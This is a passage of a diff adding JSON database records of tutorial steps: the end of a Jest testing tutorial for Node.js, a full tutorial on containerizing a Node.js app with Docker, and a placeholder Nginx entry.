+    "$oid": "67362e7e5db4f48783e1c9b5"
+  },
+  "type": "command",
+  "asc_index": 5,
+  "title": "4. Run the Tests",
+  "value": "npm test",
+  "before_description": "Now, you can run the tests using the following command:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T17:08:14.369Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:08:14.369Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67362e8f5db4f48783e1c9b6"
+  },
+  "type": "command",
+  "asc_index": 6,
+  "title": "",
+  "value": "> nodejs-jest-tutorial@1.0.0 test\n> jest\n\nPASS  ./math.test.js\n  ✓ adds 1 + 2 to equal 3 (3 ms)\n  ✓ subtracts 5 - 3 to equal 2\n  ✓ multiplies 3 * 3 to equal 9\n  ✓ divides 6 / 2 to equal 3\n  ✓ divide by zero returns error message\n\nTest Suites: 1 passed, 1 total\nTests:       5 passed, 5 total\n",
+  "before_description": "Jest will automatically find all the files with .test.js in the name and run them. You should see output similar to this:",
+  "after_description": "If all tests pass, you're ready to start writing more tests for your Node.js project!",
+  "createdAt": {
+    "$date": "2024-11-14T17:08:31.113Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:08:31.113Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67362eb35db4f48783e1c9b7"
+  },
+  "type": "code",
+  "asc_index": 7,
+  "title": "5. Mocking Functions with Jest",
+  "value": "// fetchData.js\nconst fetchData = (url) => {\n  return fetch(url)\n    .then(response => response.json())\n    .catch(error => console.error('Error:', error));\n};\n\nmodule.exports = fetchData;\n",
+  "before_description": "Jest also provides a powerful mocking functionality. Let's say you want to test a function that calls an external API or interacts with a database. You can mock those functions.\n\nHere's an example of how to mock a function.\nExample: Mocking an HTTP request\n\nLet's say you have a function that fetches data from an API:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T17:09:07.652Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:09:07.652Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67362edb5db4f48783e1c9b8"
+  },
+  "type": "code",
+  "asc_index": 8,
+  "title": "",
+  "value": "// fetchData.test.js\nconst fetchData = require('./fetchData');\n\n// Mocking the global fetch function\nglobal.fetch = jest.fn(() =>\n  Promise.resolve({\n    json: () => Promise.resolve({ data: 'sample data' }),\n  })\n);\n\ntest('fetches data successfully', async () => {\n  const result = await fetchData('https://api.example.com/data');\n  expect(result.data).toBe('sample data');\n  expect(fetch).toHaveBeenCalledWith('https://api.example.com/data');\n});\n",
+  "before_description": "You can test this function by mocking the fetch function, like so:\n",
+  "after_description": "In this example, fetch is mocked to return a Promise with the data we expect, and the test checks that fetchData correctly handles the data.",
+  "createdAt": {
+    "$date": "2024-11-14T17:09:47.213Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:09:47.213Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67362eef5db4f48783e1c9b9"
+  },
+  "type": "code",
+  "asc_index": 9,
+  "title": "6. Using Jest for Async Tests",
+  "value": "// asyncFunction.js\nconst fetchDataAsync = () => {\n  return new Promise((resolve, reject) => {\n    setTimeout(() => resolve('Async data'), 1000);\n  });\n};\n\nmodule.exports = fetchDataAsync;",
+  "before_description": "Jest supports async tests using async/await, and it also supports Promises and callback-based tests.\n\nHere's an example of testing a function that returns a promise:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T17:10:07.348Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:10:07.348Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67362ef95db4f48783e1c9ba"
+  },
+  "type": "code",
+  "asc_index": 10,
+  "title": "",
+  "value": "// asyncFunction.test.js\nconst fetchDataAsync = require('./asyncFunction');\n\ntest('fetchDataAsync returns async data', async () => {\n  const data = await fetchDataAsync();\n  expect(data).toBe('Async data');\n});\n",
+  "before_description": "Now test it:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T17:10:17.268Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:10:17.268Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67362f0b5db4f48783e1c9bb"
+  },
+  "type": "command",
+  "asc_index": 11,
+  "title": "7. Coverage Reporting",
+  "value": "npm test -- --coverage",
+  "before_description": "Jest also has a built-in coverage reporter. You can run tests with coverage to see which lines of your code are being tested and which aren't:",
+  "after_description": "This will output a coverage report in the terminal, showing you what percentage of your code is covered by tests.",
+  "createdAt": {
+    "$date": "2024-11-14T17:10:35.643Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:10:35.643Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67362f3b5db4f48783e1c9bc"
+  },
+  "type": "text",
+  "asc_index": 12,
+  "title": "8. Summary",
+  "value": "<ul><li>Set up Jest in a Node.js project.</li>\n<li>Write basic tests for functions.</li>\n<li>Test synchronous and asynchronous code.</li>\n<li>Mock functions and external dependencies.</li>\n<li>Generate a code coverage report.</li></ul>",
+  "before_description": "In this tutorial, you learned how to:",
+  "after_description": "Jest is a powerful tool, and this tutorial just scratches the surface. \nYou can explore more advanced features like snapshots, custom matchers, and integration tests as you grow more comfortable with Jest.\n\n\nFeel free to explore Jest's official documentation for more advanced topics:\nhttps://jestjs.io/docs/en/getting-started\n\n\nGood luck with your testing! 🚀",
+  "createdAt": {
+    "$date": "2024-11-14T17:11:23.497Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T17:11:45.949Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363dc95db4f48783e1c9bd"
+  },
+  "type": "command",
+  "asc_index": 0,
+  "title": "Step 1: Install Docker",
+  "value": "docker --version",
+  "before_description": "First, you need to install Docker on your machine. Follow the instructions for your operating system:\n\n    <ul><li>Windows: Docker Desktop for Windows</li>\n    <li>macOS: Docker Desktop for macOS</li>\n    <li>Linux: Install Docker Engine on Linux</li></ul>\n\nAfter installation, verify that Docker is working by running the following command in your terminal:",
+  "after_description": "You should see the Docker version if everything is installed correctly.",
+  "createdAt": {
+    "$date": "2024-11-14T18:13:29.719Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:13:29.719Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363df45db4f48783e1c9be"
+  },
+  "type": "command",
+  "asc_index": 1,
+  "title": "Step 2: Create a Simple Node.js Application",
+  "value": "mkdir node-docker-example\ncd node-docker-example\n",
+  "before_description": "Let's create a simple Node.js application that we can run inside a Docker container.\n\n    1 Create a new directory for the project:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:14:12.070Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:14:12.070Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363e0a5db4f48783e1c9bf"
+  },
+  "type": "command",
+  "asc_index": 2,
+  "title": "",
+  "value": "npm init -y",
+  "before_description": "2 Initialize a new Node.js project:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:14:34.111Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:14:34.111Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363e1b5db4f48783e1c9c0"
+  },
+  "type": "code",
+  "asc_index": 3,
+  "title": "",
+  "value": "// index.js\nconst http = require('http');\n\nconst hostname = '0.0.0.0';\nconst port = 3000;\n\nconst server = http.createServer((req, res) => {\n  res.statusCode = 200;\n  res.setHeader('Content-Type', 'text/plain');\n  res.end('Hello, Docker World!\\n');\n});\n\nserver.listen(port, hostname, () => {\n  console.log(`Server running at http://${hostname}:${port}/`);\n});",
+  "before_description": "3 Create an index.js file with a basic Node.js server:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:14:51.268Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:14:51.268Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363e2a5db4f48783e1c9c1"
+  },
+  "type": "code",
+  "asc_index": 4,
+  "title": "",
+  "value": "{\n  \"name\": \"node-docker-example\",\n  \"version\": \"1.0.0\",\n  \"description\": \"Node.js app to run inside Docker\",\n  \"main\": \"index.js\",\n  \"scripts\": {\n    \"start\": \"node index.js\"\n  },\n  \"dependencies\": {}\n}",
+  "before_description": "4 Create a package.json file with the following content (ensure start script is defined):",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:15:06.821Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:15:06.821Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363e9a5db4f48783e1c9c2"
+  },
+  "type": "code",
+  "asc_index": 5,
+  "title": "Step 3: Create a Dockerfile",
+  "value": "# Use the official Node.js image from the Docker Hub\nFROM node:16\n\n# Set the working directory inside the container\nWORKDIR /usr/src/app\n\n# Copy package.json and package-lock.json to install dependencies\nCOPY package*.json ./\n\n# Install the dependencies\nRUN npm install\n\n# Copy the rest of the application files\nCOPY . .\n\n# Expose the application port (3000)\nEXPOSE 3000\n\n# Define the command to run your app\nCMD [\"npm\", \"start\"]",
+  "before_description": "Now, let's create a Dockerfile, which contains instructions for building a Docker image for our Node.js app.\n\n1 Create a new file named Dockerfile (no extension):",
+  "after_description": "Explanation:\n\n    <ul><li>FROM node:16: This pulls the official Node.js image version 16 from Docker Hub.</li>\n    <li>WORKDIR /usr/src/app: This sets the working directory inside the container where the app will be stored.</li>\n    <li>COPY package*.json ./: This copies package.json and package-lock.json into the container to install the dependencies.</li>\n    <li>RUN npm install: Installs the app's dependencies.</li>\n    <li>COPY . .: Copies the rest of the application files into the container.</li>\n    <li>EXPOSE 3000: Exposes port 3000 to access the app from outside the container.</li>\n    <li>CMD [\"npm\", \"start\"]: Runs the application using the npm start command.</li></ul>",
+  "createdAt": {
+    "$date": "2024-11-14T18:16:58.187Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:16:58.187Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363eba5db4f48783e1c9c3"
+  },
+  "type": "command",
+  "asc_index": 6,
+  "title": "Step 4: Build the Docker Image",
+  "value": "docker build -t node-docker-example .",
+  "before_description": "Now that we have our Dockerfile, let's build the Docker image.\n\n1 In the project directory, run the following command:",
+  "after_description": "This command will:\n\n    Build a Docker image using the current directory (.).\n    Tag the image as node-docker-example.",
+  "createdAt": {
+    "$date": "2024-11-14T18:17:30.412Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:17:30.412Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363ecd5db4f48783e1c9c4"
+  },
+  "type": "code",
+  "asc_index": 7,
+  "title": "",
+  "value": "docker images",
+  "before_description": "2 Once the build process is complete, you should see an image listed when you run:",
+  "after_description": "The output will list all available Docker images, including the node-docker-example image.",
+  "createdAt": {
+    "$date": "2024-11-14T18:17:49.752Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:17:49.752Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363f175db4f48783e1c9c5"
+  },
+  "type": "command",
+  "asc_index": 8,
+  "title": "Step 5: Run the Docker Container",
+  "value": "docker run -p 3000:3000 node-docker-example",
+  "before_description": "To run the Docker container from the image we just created, use the following command:",
+  "after_description": "\nExplanation:\n    <ul><li>-p 3000:3000: This maps port 3000 of your local machine to port 3000 inside the container (the port the Node.js app is listening on).</li>\n    <li>node-docker-example: This is the name of the image we built.</li></ul>\nOnce the container is running, open your browser and go to http://localhost:3000. You should see the message \"Hello, Docker World!\"",
+  "createdAt": {
+    "$date": "2024-11-14T18:19:03.026Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:25:52.140Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363f3e5db4f48783e1c9c6"
+  },
+  "type": "command",
+  "asc_index": 9,
+  "title": "Step 6: Push the Docker Image to Docker Hub (Optional)",
+  "value": "docker login",
+  "before_description": "If you want to share your Docker image, you can push it to Docker Hub.\n\n1 First, log in to Docker Hub:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:19:42.689Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:19:42.689Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363f4e5db4f48783e1c9c7"
+  },
+  "type": "command",
+  "asc_index": 10,
+  "title": "",
+  "value": "docker tag node-docker-example <your-username>/node-docker-example",
+  "before_description": "2 Tag your image with your Docker Hub username:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:19:58.970Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:19:58.970Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363f8b5db4f48783e1c9c8"
+  },
+  "type": "command",
+  "asc_index": 11,
+  "title": "",
+  "value": "docker push <your-username>/node-docker-example",
+  "before_description": "3 Push the image to Docker Hub:",
+  "after_description": "Replace &lt;your-username&gt; with your Docker Hub username.",
+  "createdAt": {
+    "$date": "2024-11-14T18:20:59.862Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:21:12.835Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363fac5db4f48783e1c9c9"
+  },
+  "type": "code",
+  "asc_index": 12,
+  "title": "Step 7: Using Docker Compose for Multi-Container Applications (Optional)",
+  "value": "version: '3'\nservices:\n  app:\n    build: .\n    ports:\n      - \"3000:3000\"\n    volumes:\n      - .:/usr/src/app\n    environment:\n      NODE_ENV: development",
+  "before_description": "For more complex applications, you might need to run multiple containers (e.g., a Node.js app and a database). Docker Compose simplifies this process.\n\n1 Create a docker-compose.yml file:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:21:32.441Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:21:32.441Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363fda5db4f48783e1c9ca"
+  },
+  "type": "command",
+  "asc_index": 13,
+  "title": "",
+  "value": "docker-compose up",
+  "before_description": "2 Run the application with Docker Compose:",
+  "after_description": "This command will:\n\n    <ul><li>Build the Docker image based on the Dockerfile.</li>\n    <li>Start the container and expose the app on port 3000.</li></ul>",
+  "createdAt": {
+    "$date": "2024-11-14T18:22:18.371Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:22:18.371Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "67363fe85db4f48783e1c9cb"
+  },
+  "type": "command",
+  "asc_index": 14,
+  "title": "",
+  "value": "docker-compose down",
+  "before_description": "To stop the application, use:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:22:32.740Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:22:32.740Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "673640005db4f48783e1c9cc"
+  },
+  "type": "command",
+  "asc_index": 15,
+  "title": "Step 8: Clean Up",
+  "value": "docker container prune",
+  "before_description": "After you're done with the tutorial, don't forget to clean up your containers and images.\n\n1 To remove all stopped containers:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:22:56.256Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:22:56.256Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "673640095db4f48783e1c9cd"
+  },
+  "type": "command",
+  "asc_index": 16,
+  "title": "",
+  "value": "docker image prune -a",
+  "before_description": "2 To remove all unused images:",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:23:05.841Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:23:05.841Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "673640425db4f48783e1c9ce"
+  },
+  "type": "text",
+  "asc_index": 17,
+  "title": "Conclusion",
+  "value": "In this tutorial, you have learned how to:\n<ul><li>Set up a Node.js application.</li>\n    <li>Create a Dockerfile to containerize the app.</li>\n    <li>Build and run Docker containers.</li>\n    <li>Optionally push Docker images to Docker Hub.</li>\n    <li>Optionally use Docker Compose for managing multi-container applications.</li></ul>\n\nDocker is a powerful tool for creating consistent environments for your applications, and mastering Docker is essential for modern software development.",
+  "before_description": "",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:24:02.702Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:26:53.806Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "673641145db4f48783e1c9cf"
+  },
+  "type": "text",
+  "asc_index": 18,
+  "title": "",
+  "value": "Happy coding and enjoy Dockerizing your applications! 🚀",
+  "before_description": "",
+  "after_description": "",
+  "createdAt": {
+    "$date": "2024-11-14T18:27:32.407Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:27:32.407Z"
+  }
+},
+{
+  "_id": {
+    "$oid": "673645635db4f48783e1c9d0"
+  },
+  "type": "code",
+  "asc_index": 0,
+  "title": "Nginx For Beginner",
+  "value": "Nginx For Beginner",
+  "before_description": "Nginx For Beginner",
+  "after_description": "Nginx For Beginner",
+  "createdAt": {
+    "$date": "2024-11-14T18:45:55.310Z"
+  },
+  "updatedAt": {
+    "$date": "2024-11-14T18:45:55.310Z"
+  }
+}]
